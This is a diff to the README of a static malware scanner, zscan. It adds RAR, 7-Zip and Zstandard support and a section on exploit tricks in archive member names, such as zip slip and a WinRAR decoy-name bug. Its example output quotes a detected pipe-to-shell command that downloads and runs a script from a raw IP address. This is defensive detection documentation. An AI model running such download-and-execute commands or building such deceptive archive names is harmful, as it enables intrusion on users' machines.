@@ -11,7 +11,7 @@ opened in memory, never extracted to disk.
 | Check | What it looks for |
 |---|---|
 | Hashes | MD5, SHA-1, SHA-256 of every file |
-| Archives | Looks inside zip (incl. docx, jar, apk, whl), tar, gzip, bzip2 and xz, up to 3 levels deep, in memory. Flags zip bombs (overlapping entries, or compression beyond 1000:1 that would expand to 1 GiB or more; smaller members are simply read) and password-protected members. An archive takes the verdict of its worst member, shown as `outer.zip!inner/file.exe`. rar, 7z and zstd are recognised but not opened, and say so (see "Not fully scanned"). |
+| Archives | Looks inside zip (incl. docx, jar, apk, whl), tar, gzip, bzip2, xz, Zstandard, 7-Zip and RAR, up to 3 levels deep, in memory. Flags zip bombs (overlapping entries, or compression beyond 1000:1 that would expand to 1 GiB or more; smaller members are simply read), password-protected members, and member names that exploits use (see "Tricks in member names"). An archive takes the verdict of its worst member, shown as `outer.zip!inner/file.exe`. |
 | Community YARA | `zscan --update` downloads the [YARA-Forge](https://github.com/YARAHQ/yara-forge) rule package (about 5,000 curated rules in `core`) and loads it automatically from then on |
 | Bundled YARA | Starter rules in `zscan/rules/` (EICAR, UPX packing for Windows and Linux files, ransomware recovery-blocking commands, injection API strings in programs and in scripts that call Windows directly, Office auto-exec macros, PHP webshells), or your own with `-r` |
 | Threat intel | Offline known-bad hash lists (`--hashlist`, plus the MalwareBazaar list from `--update`). With `--intel`: CIRCL hashlookup (known-good files), MalwareBazaar and VirusTotal. Only hashes are sent, never file contents. |
@@ -58,23 +58,24 @@ Example (real output):
 MALICIOUS  score=100  samples/eicar.com
     type=text size=68 entropy=4.872 sha256=275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f
     [CRIT] YARA: EICAR_Test_File  (EICAR antivirus test file (harmless industry test string))
-CLEAN      score=  0  samples/old.rar
-    ~ not fully scanned: RAR archive: contents not scanned (format not supported)
+SUSPICIOUS score= 35  samples/invoice.rar
+    type=rar size=184 entropy=5.732 sha256=7f682bc752ab54f18fe90b2d7cf96497f85984cd6ec7972771b6ddf08bf0a421
+    [HIGH] Decoy name with a program behind a space (WinRAR CVE-2023-38831)  (Invoice.pdf .cmd)
 SUSPICIOUS score= 25  samples/setup.sh
     type=script size=54 entropy=4.54 sha256=2c67fe11ad08cce646f010aed281829378b535fa52283cf6a1d061cdd58668ef
     [MED ] Pipe-to-shell download from a raw IP address  (e.g. 'curl -s http://203.0.113.5:8080/x.sh | bash\n')
     [LOW ] Pipe-to-shell download  (e.g. 'curl -s http://203.0.113.5:8080/x.sh | bash\n')
     [LOW ] URL with raw IP address  (e.g. 'http://203.0.113.5:8080/x.sh | bash\n')
 
-Scanned 3 file(s): 1 clean, 1 suspicious, 1 malicious, 0 skipped, 0 error; 1 not fully scanned
+Scanned 3 file(s) in 0:00:00: 0 clean, 2 suspicious, 1 malicious, 0 skipped, 0 error
 ```
 
 ### Not fully scanned
 
 A "clean" verdict only covers what zscan could look at. When it could not check something, it
 says so in text and JSON (`unscanned`, and `partly_scanned` in the summary) and keeps the verdict
-as it is: formats it cannot open (rar, 7z, zstd), corrupt archives, password-protected or oversized
-archive members, archives nested too deep or with too many members, and YARA rules that timed out.
+as it is: corrupt archives, the parts of RAR and 7-Zip archives that libarchive cannot unpack (all of
+them without libarchive), password-protected or oversized archive members, archives nested too deep or with too many members, and YARA rules that timed out.
 Files over `--max-size` are listed as `skipped`.
 
 ### Parallel scanning (`-j`)
@@ -155,6 +156,43 @@ per program on average (Office's biggest files took a few seconds), which adds a
 whole-drive scan, and found 4 changed after they were signed. Other files are checked only when
 something else flags them. Archives and their members are not checked. Use `--no-signatures` to count signed files like unsigned ones. JSON reports carry the result as
 `signature` (`status`, `kind`, `signer`, `reason`) for every checked file.
+
+### RAR, 7-Zip and Zstandard
+
+These are unpacked by libarchive, through a small built-in binding. Windows 10 and 11 have it built
+in (`System32\archiveint.dll`, which Windows' own `tar.exe` and File Explorer use), Linux has it as
+the `libarchive13` package and macOS ships it. `ZSCAN_LIBARCHIVE` can point at another copy. RAR
+member lists come from [rarfile](https://github.com/markokr/rarfile) (pure Python), because
+libarchive does not notice RAR 5 passwords. As with zip and tar, everything happens in memory:
+nothing is written to disk and no program is started (rarfile would run `unrar` to read the
+compressed comments of old archives; ZScan turns that off).
+
+- In a solid archive a member can only be reached by unpacking everything before it, so ZScan stops
+  once that would add up to more than 512 MiB (`Limits.max_work_bytes`). 7-Zip archives count as
+  solid, because libarchive cannot tell.
+- libarchive cannot unpack solid RAR 4 archives past their first member, password-protected members,
+  or a member that continues in another part of a multi-part archive. Each is reported as not fully
+  scanned, and the member names are still checked.
+- Without libarchive these files are reported as not fully scanned, and RAR member names are still
+  checked.
+
+### Tricks in member names
+
+Some archive attacks give themselves away by their member names alone. In every kind of archive,
+ZScan flags:
+
+- names that climb out of the folder they unpack to (`../`, `C:\`, `\\server\`): HIGH. This is
+  "zip slip". WinRAR's ACE bug (CVE-2018-20250) used it to drop programs into the Startup folder, and
+  CVE-2025-8088 hid the `..\` steps in an NTFS stream name.
+- absolute paths such as `/etc/cron.d/job`: MED
+- a decoy name with a program behind a space, `Invoice.pdf .cmd` (WinRAR CVE-2023-38831): HIGH
+- programs disguised with a document extension, such as `beach.jpg.exe`: MED
+- programs hidden in an NTFS stream of another file, such as `readme.txt:update.exe`: MED
+- names reversed by a right-to-left override character, so that `invoice[RLO]fdp.exe` shows as
+  `invoiceexe.pdf`: MED
+
+Each trick counts once per archive, however many members use it. Names are checked even for members
+that could not be unpacked, such as password-protected ones.
 
 ### Community rules (`--update`)
 
@@ -282,7 +320,8 @@ test data, and members over 64 MiB.
 ## Limits (it's a prototype)
 
 - Static only, so it is easy to evade with obfuscation, and it cannot see behaviour.
-- No rar, 7z or zstd unpacking, no Mach-O structure checks, files over 64 MiB are skipped.
+- Solid RAR 4 archives are read only up to their first member, and password-protected archives can't
+  be opened. No Mach-O structure checks; files over 64 MiB are skipped.
 - The ML check covers ELF, PDF and APK files only (not Windows programs, scripts or Office files) and
   its accuracy through zscan is not yet measured, see "ML check".
 - Heuristics are tuned on one Linux machine and one Windows PC. Expect some noise on other kinds of
